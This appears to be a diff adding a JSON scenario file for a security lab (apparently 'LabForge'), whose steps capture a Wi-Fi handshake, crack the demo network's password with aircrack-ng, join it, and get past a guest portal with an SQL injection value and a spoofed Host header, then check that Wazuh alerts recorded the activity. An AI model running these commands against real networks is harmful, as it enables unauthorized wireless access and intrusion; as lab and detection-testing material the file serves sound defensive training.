@@ -1,0 +1,94 @@
+{
+  "steps": [
+    {
+      "title": "Find the network on the air",
+      "on_node": "kali-wifi",
+      "command": "W=$(iw dev | awk '$1==\"Interface\"{print $2}' | sort | head -1); nmcli dev set $W managed no 2>/dev/null; rfkill unblock all 2>/dev/null; ip link set $W up; for i in 1 2 3 4 5 6; do iw dev $W scan > /tmp/air.txt 2>&1; grep -q LabForge-Demo-AP /tmp/air.txt && break; sleep 3; done; grep SSID /tmp/air.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali-wifi",
+        "command": "grep -q 'SSID: LabForge-Demo-AP' /tmp/air.txt"
+      }
+    },
+    {
+      "title": "Listen on its channel",
+      "on_node": "kali-wifi",
+      "command": "W=$(iw dev | awk '$1==\"Interface\"{print $2}' | sort | head -1); ip link set $W down; iw dev $W set type monitor; ip link set $W up; iw dev $W set channel 6; rm -f /tmp/air.pcap; setsid tcpdump -Z root -U -i $W -w /tmp/air.pcap </dev/null >/tmp/air.log 2>&1 & sleep 3",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali-wifi",
+        "command": "[ $(stat -c %s /tmp/air.pcap) -gt 100 ]"
+      }
+    },
+    {
+      "title": "Another device joins",
+      "on_node": "ap-second",
+      "command": "W=$(iw dev | awk '$1==\"Interface\"{print $2}' | sort | head -1); systemctl stop hostapd; ip link set $W down; iw dev $W set type managed; ip link set $W up; wpa_passphrase LabForge-Demo-AP LabForgeDemo123 > /tmp/join.conf; wpa_supplicant -B -i $W -c /tmp/join.conf -P /tmp/join.pid; for i in $(seq 1 20); do sleep 2; iw dev $W link > /tmp/join.txt; grep -q 'SSID: LabForge-Demo-AP' /tmp/join.txt && break; done; sleep 4; kill $(cat /tmp/join.pid); sleep 2; systemctl start hostapd; cat /tmp/join.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "ap-second",
+        "command": "grep -q 'SSID: LabForge-Demo-AP' /tmp/join.txt"
+      }
+    },
+    {
+      "title": "Crack the password from what was recorded",
+      "on_node": "kali-wifi",
+      "command": "pkill -f /tmp/air.pcap; sleep 1; printf 'password\\nsunshine1\\nLabForgeDemo123\\nqwertyuiop\\n' > /tmp/words.txt; aircrack-ng -e LabForge-Demo-AP -w /tmp/words.txt /tmp/air.pcap > /tmp/crack.txt 2>&1 </dev/null; tail -c 1500 /tmp/crack.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali-wifi",
+        "command": "grep -q 'KEY FOUND! \\[ LabForgeDemo123 \\]' /tmp/crack.txt"
+      }
+    },
+    {
+      "title": "Join with the cracked password and get an address",
+      "on_node": "kali-wifi",
+      "command": "W=$(iw dev | awk '$1==\"Interface\"{print $2}' | sort | head -1); key=$(sed -n 's/.*KEY FOUND! \\[ \\(.*\\) \\].*/\\1/p' /tmp/crack.txt | head -1); ip link set $W down; iw dev $W set type managed; ip link set $W up; wpa_passphrase LabForge-Demo-AP \"$key\" > /tmp/join.conf; wpa_supplicant -B -i $W -c /tmp/join.conf -P /tmp/join.pid; for i in $(seq 1 20); do sleep 2; iw dev $W link | grep -q 'SSID: LabForge-Demo-AP' && break; done; if command -v dhclient >/dev/null; then dhclient -1 -pf /tmp/dhclient.pid $W; else dhcpcd -1 -4 -G -C resolv.conf $W; fi; ip -4 -o addr show dev $W",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali-wifi",
+        "command": "W=$(iw dev | awk '$1==\"Interface\"{print $2}' | sort | head -1); ip -4 -o addr show dev $W | grep -q 'inet 10\\.50\\.50\\.'"
+      }
+    },
+    {
+      "title": "Get past the guest portal",
+      "on_node": "kali-wifi",
+      "command": "curl -s -m 20 http://10.50.50.1/ > /tmp/portal.txt; curl -s -m 20 --data-urlencode 'mac=02:00:00:00:00:99' -d name=guest01 http://10.50.50.1/login >/dev/null; curl -s -m 20 --data-urlencode \"mac=' OR '1'='1\" -d name=x http://10.50.50.1/login > /tmp/inject.txt; curl -s -m 20 -H 'Host: portal.internal' http://10.50.50.1/admin > /tmp/admin.txt; cat /tmp/inject.txt /tmp/admin.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali-wifi",
+        "command": "grep -q 'Lounge WiFi' /tmp/portal.txt && grep -q 'Authorized. [1-9][0-9]* prior' /tmp/inject.txt && grep -q guest01 /tmp/admin.txt"
+      }
+    },
+    {
+      "title": "Wazuh saw the device join",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100101\"' | grep -q '\"name\":\"ap-target\"'"
+      }
+    },
+    {
+      "title": "Wazuh saw the handshake",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100104\"' | grep -q '\"name\":\"ap-target\"'"
+      }
+    },
+    {
+      "title": "Leave the network",
+      "on_node": "kali-wifi",
+      "command": "W=$(iw dev | awk '$1==\"Interface\"{print $2}' | sort | head -1); if [ -f /tmp/dhclient.pid ]; then kill $(cat /tmp/dhclient.pid); else dhcpcd -k $W; fi; kill $(cat /tmp/join.pid); sleep 2; ip addr flush dev $W; rm -f /tmp/air.* /tmp/join.* /tmp/words.txt /tmp/crack.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali-wifi",
+        "command": "W=$(iw dev | awk '$1==\"Interface\"{print $2}' | sort | head -1); ! iw dev $W link | grep -q LabForge && ! ip -4 -o addr show dev $W | grep -q inet"
+      }
+    }
+  ],
+  "break": {
+    "on_node": "ap-target",
+    "command": "systemctl stop hostapd"
+  }
+}
